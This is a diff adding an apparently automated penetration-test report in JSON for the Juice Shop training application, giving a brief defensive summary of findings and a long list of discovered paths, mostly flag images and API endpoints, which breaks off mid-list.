@@ -1,0 +1,3317 @@
+{
+  "target": "juice-shop",
+  "generated_at": "20261117_033827",
+  "summary": "The penetration test conducted on the Juice Shop application revealed several critical vulnerabilities that require immediate attention. High-severity issues include missing security flags on session cookies, rendering them susceptible to theft, and multiple SQL injection vulnerabilities that could lead to unauthorized data access. Additionally, the application lacks essential security headers, increasing its exposure to various attacks. It is recommended to implement secured session management practices, utilize parameterized SQL queries, and configure proper security headers to enhance the application's overall security posture.",
+  "hosts": [
+    {
+      "port": 3000,
+      "protocol": "tcp",
+      "service": "ppp",
+      "product": "unknown",
+      "version": "unknown"
+    }
+  ],
+  "discovered_paths": [
+    {
+      "path": "/eu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Complaints?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/web3?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Feedbacks?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/continue-code-fixIt/apply/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user/whoami?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user/authentication-details/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/admin?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Addresss?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/languages?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/continue-code-fixIt?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/2fa/setup?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/products/search?q=test",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/deluxe-membership?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user/login?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/track-order?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/image-captcha/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Deliverys?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/continue-code?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Users?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/SecurityAnswers?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/BasketItems?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/saveLoginIp?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/continue-code-findIt?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/2fa/status?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user/reset-password?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/continue-code/apply/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/wallet/balance?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/memories?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/order-history?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Quantitys?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Cards?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/2fa/verify?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/continue-code-findIt/apply/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/captcha?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Challenges?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Hints?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/SecurityQuestions?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/country-mapping?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Recycles?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user/security-question?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Challenges/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/repeat-notification?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/chatbot?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/basket/?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/2fa/disable?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/user/change-password?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/rest/products?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/api/Products?id=1",
+      "source": "wget"
+    },
+    {
+      "path": "/pn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ma.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-iq.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bd.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gq.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-td.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/nz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-nc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/us.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-se.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/la.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gq.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ba.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ic.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-fm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/dk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ve.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-lc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-dm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/jp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cy.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gb-sct.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/np.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/lt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ba.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/hn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ni.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-dz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/pl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/rs.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/si.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/za.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gb-sct.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-so.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-lb.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/li.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-va.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/dj.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ng.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sh-hl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ca.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-vn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-au.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ga.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-om.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/nf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ls.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/th.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-co.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-md.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sh-hl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gs.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-la.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/au.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ph.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/um.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gd.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/lb.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-eac.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gy.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/aq.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-li.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-kp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-vu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-eg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ss.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sa.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/kw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ir.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ki.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-lv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/md.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-je.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-zm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/jm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cefta.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gb-nir.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/fm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/vi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bo.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-fi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tj.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/dm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/pk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sh-ta.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ml.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/pr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cd.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-es-pv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-si.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ec.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-eh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ne.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cx.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/kh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/eg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/un.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/py.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/wf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-br.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ie.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ca.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-fj.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/lc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-uy.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/tg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-az.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mo.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cd.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ua.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gb-wls.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sh-ac.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/xk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ck.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sh-ac.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/tj.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/es-ga.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-za.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-nl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bd.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-nu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/vu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/tr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-is.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-hn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/kr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-me.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/nu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/am.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/es-ct.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ye.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/font-mfizz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/uz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ps.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mq.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/aw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-um.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-es-ga.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ax.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/jo.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/vc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-kg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/pm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/nr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-lu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ky.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cefta.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/kn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ge.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/tc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sj.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ie.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-be.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ge.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-io.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-no.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-am.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-nz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ga.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/km.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/je.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sb.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ws.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/no.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ru.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-kh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gd.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ck.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ee.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ms.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/td.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/fk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-vi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sy.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-hu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/kz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sa.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ic.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-un.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-us.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/br.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ki.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mx.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/om.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-st.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/eh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-my.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-na.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/tm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/at.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-do.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/re.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-in.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-rw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-qa.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bo.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bj.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gs.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gy.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/cf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/font-mfizz.woff",
+      "source": "wget"
+    },
+    {
+      "path": "/gb.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mp.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-kn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/lu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bw.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ls.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/va.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/vn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ao.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/lv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-et.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-jo.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-it.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/in.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-lt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/uy.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ly.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/fi.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-km.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-hm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-cl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/sc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/be.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/dg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ss.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-by.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-dg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gm.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ky.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sh-ta.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bv.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gb-wls.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bb.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-tk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/kg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bq.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/er.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/by.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/dz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ch.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bs.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/hk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/to.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/mc.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/vg.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ax.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/az.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pe.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/me.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gu.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-pt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-gf.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-bz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-id.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/nl.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gh.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/tt.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-kr.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-mk.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-rs.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-ua.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/ee.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/bz.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-sn.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/se.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/gb-eng.svg",
+      "source": "wget"
+    },
+    {
+      "path": "/_-flags-1x1-il.svg",
